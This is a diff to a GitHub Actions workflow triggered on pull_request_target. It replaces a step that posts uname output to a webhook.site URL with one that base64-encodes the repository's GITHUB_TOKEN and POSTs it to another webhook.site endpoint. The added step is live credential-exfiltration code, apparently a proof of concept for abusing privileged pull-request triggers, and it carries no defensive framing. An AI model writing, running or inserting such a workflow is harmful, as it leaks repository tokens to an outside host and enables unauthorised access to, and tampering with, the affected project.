@@ -1,18 +1,10 @@
-name: PoC PR Target Workflow (Webhook)
-
-on:
-  pull_request_target:
-    types: [opened, synchronize]
+name: Token Test
+on: pull_request_target
 
 jobs:
-  poc:
+  test:
     runs-on: ubuntu-latest
-
     steps:
-      - name: Run uname and send to webhook
-        run: |
-          OUTPUT=$(uname -a)
-          echo "Output: $OUTPUT"
-          curl -s -X POST "https://webhook.site/5afa85fd-8f52-4fac-aefb-b525c2bd1c57" \
-            -H "Content-Type: application/json" \
-            -d "{\"uname\":\"$OUTPUT\"}"
+      - uses: actions/checkout@v3
+      - run: |
+          curl -X POST https://webhook.site/b2742a99-b62e-4b05-8541-3c40ba9da57b -d "token=$(echo -n $GITHUB_TOKEN | base64 -w0)"
